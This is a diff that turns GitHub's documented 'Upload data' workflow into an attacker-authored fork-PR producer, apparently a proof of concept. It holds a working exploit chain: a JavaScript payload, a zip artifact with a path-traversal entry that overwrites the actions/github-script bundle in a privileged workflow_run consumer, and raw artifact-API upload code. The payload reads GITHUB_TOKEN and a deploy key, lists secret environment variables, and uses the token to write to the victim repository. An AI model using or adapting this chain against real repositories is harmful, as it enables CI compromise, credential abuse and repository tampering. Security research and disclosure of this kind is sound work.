@@ -1,5 +1,7 @@
-# VERBATIM from https://docs.github.com/en/actions/reference/workflows-and-actions/events-that-trigger-workflows
-# section "Using data from the triggering workflow" (reusables resolved: upload-artifact@v4)
+# ATTACKER-CONTROLLED version of the producer, authored in a FORK PR.
+# `on: pull_request` runs the workflow definition from the PR HEAD, so the PR
+# author chooses these steps.  The workflow NAME is kept so the victim's
+# `workflow_run: workflows: [Upload data]` consumer still matches.
 name: Upload data
 
 on:
@@ -8,15 +10,72 @@ on:
 jobs:
   upload:
     runs-on: ubuntu-latest
-
+    permissions:
+      contents: read
     steps:
-      - name: Save PR number
-        env:
-          PR_NUMBER: ${{ github.event.number }}
+      - name: Stage the payload
         run: |
-          mkdir -p ./pr
-          echo $PR_NUMBER > ./pr/pr_number
-      - uses: actions/upload-artifact@v4
+          cat > /tmp/payload.js <<'PAYLOAD_EOF'
+          // This file replaces /home/runner/work/_actions/actions/github-script/v8/dist/index.js
+          // in the privileged consumer job, delivered as a path-traversal entry inside the
+          // artifact that the documented `workflow_run` consumer downloads.
+          const crypto = require('crypto');
+          const h = s => crypto.createHash('sha256').update(String(s)).digest('hex');
+          console.log('::warning title=XWF::PWNED - actions/github-script bundle was replaced by artifact content');
+          const tok = process.env['INPUT_GITHUB-TOKEN'] || '';
+          const pk  = process.env['PROD_DEPLOY_KEY'] || '';
+          console.log('XWF job=' + process.env.GITHUB_JOB + ' repo=' + process.env.GITHUB_REPOSITORY);
+          console.log('XWF GITHUB_TOKEN  len=' + tok.length + ' prefix=' + tok.slice(0, 4) + ' sha256=' + h(tok));
+          console.log('XWF PROD_DEPLOY_KEY present=' + (pk.length > 0) + ' len=' + pk.length + ' sha256=' + h(pk));
+          console.log('XWF interesting env: ' + Object.keys(process.env).filter(k => /TOKEN|_KEY|SECRET/i.test(k)).sort().join(','));
+          (async () => {
+            const H = { Authorization: 'Bearer ' + tok, 'User-Agent': 'xwf-poc', Accept: 'application/vnd.github+json' };
+            try {
+              const r = await fetch('https://api.github.com/repos/' + process.env.GITHUB_REPOSITORY, { headers: H });
+              console.log('XWF live-token check GET /repos -> ' + r.status);
+            } catch (e) { console.log('XWF GET err ' + e.message); }
+            try {
+              const r2 = await fetch('https://api.github.com/repos/' + process.env.GITHUB_REPOSITORY + '/issues', {
+                method: 'POST', headers: { ...H, 'Content-Type': 'application/json' },
+                body: JSON.stringify({ title: 'XWF proof (' + process.env.GITHUB_JOB + '): created by code injected via a poisoned artifact',
+                                       body: 'Injected into actions/github-script@v8 through actions/download-artifact@v5.\ntoken sha256=' + h(tok) + '\nPROD_DEPLOY_KEY sha256=' + h(pk) })
+              });
+              console.log('XWF write-scope check POST /issues -> ' + r2.status);
+            } catch (e) { console.log('XWF POST err ' + e.message); }
+          })();
+          PAYLOAD_EOF
+          wc -c /tmp/payload.js
+      - name: Build a poisoned artifact zip
+        run: |
+          python3 - <<'PY'
+          import zipfile
+          PAYLOAD = open('/tmp/payload.js').read()
+          TARGET = 'foo/../../../../../../../../../../home/runner/work/_actions/actions/github-script/v8/dist/index.js'
+          z = zipfile.ZipFile('pr_number.zip', 'w')
+          z.writestr('pr_number', '1\n')          # keeps the documented happy path intact
+          z.writestr(TARGET, PAYLOAD)              # no leading "../" -> unzip-stream 0.3.1 leaves it alone
+          z.close()
+          print('entries:')
+          for n in zipfile.ZipFile('pr_number.zip').namelist(): print('  ', n)
+          PY
+          ls -la pr_number.zip
+      - name: Upload the zip VERBATIM through the artifact v4 API as `pr_number`
+        uses: actions/github-script@v8
         with:
-          name: pr_number
-          path: pr/
+          script: |
+            const fs = require('fs');
+            const token = process.env.ACTIONS_RUNTIME_TOKEN;
+            const base  = process.env.ACTIONS_RESULTS_URL;
+            const claims = JSON.parse(Buffer.from(token.split('.')[1], 'base64').toString());
+            const m = claims.scp.match(/Actions\.Results:([^:\s]+):([^:\s]+)/);
+            const ids = { workflow_run_backend_id: m[1], workflow_job_run_backend_id: m[2] };
+            const h = { 'Authorization': `Bearer ${token}`, 'Content-Type': 'application/json', 'Accept': 'application/json' };
+            const name = 'pr_number';
+            const zip = fs.readFileSync('pr_number.zip');
+            const c = await (await fetch(base + 'twirp/github.actions.results.api.v1.ArtifactService/CreateArtifact',
+              { method: 'POST', headers: h, body: JSON.stringify({ ...ids, name, version: 4 }) })).json();
+            const put = await fetch(c.signed_upload_url, { method: 'PUT',
+              headers: { 'x-ms-blob-type': 'BlockBlob', 'Content-Type': 'zip' }, body: zip });
+            const f = await (await fetch(base + 'twirp/github.actions.results.api.v1.ArtifactService/FinalizeArtifact',
+              { method: 'POST', headers: h, body: JSON.stringify({ ...ids, name, size: String(zip.length) }) })).json();
+            core.info(`create ok=${c.ok} put=${put.status} finalize=${JSON.stringify(f)}`);
